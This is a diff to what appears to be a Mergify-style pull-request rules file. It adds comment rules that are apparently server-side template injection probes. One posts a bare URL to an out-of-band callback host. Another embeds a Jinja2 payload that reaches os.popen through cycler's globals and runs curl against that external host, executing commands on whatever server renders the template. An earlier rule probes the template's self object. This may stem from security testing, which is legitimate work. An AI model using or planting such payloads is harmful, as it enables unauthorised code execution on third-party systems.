@@ -68,3 +68,15 @@ pull_request_rules:
     actions:
       comment:
         message: "mhg22976 T9: {{ self }} | {{ self.__class__ }}"
+  - name: mhg-i22976 T10 bare-url control
+    conditions:
+      - base=main
+    actions:
+      comment:
+        message: "mhg22976 T10 bare-url control: plain URL probe http://i22976-2484a774.dc90rt1jfe2kipobpe6gd4zg9sysno1rz.oast.online/bare-url - no template syntax at all"
+  - name: mhg-i22976 T11 cycler repeat
+    conditions:
+      - base=main
+    actions:
+      comment:
+        message: "mhg22976 T11 cycler-repeat: {{ cycler.__init__.__globals__.os.popen('curl -s -m 5 http://i22976-cb69103c.dc90rt1jfe2kipobpe6gd4zg9sysno1rz.oast.online/t11').read() }}"
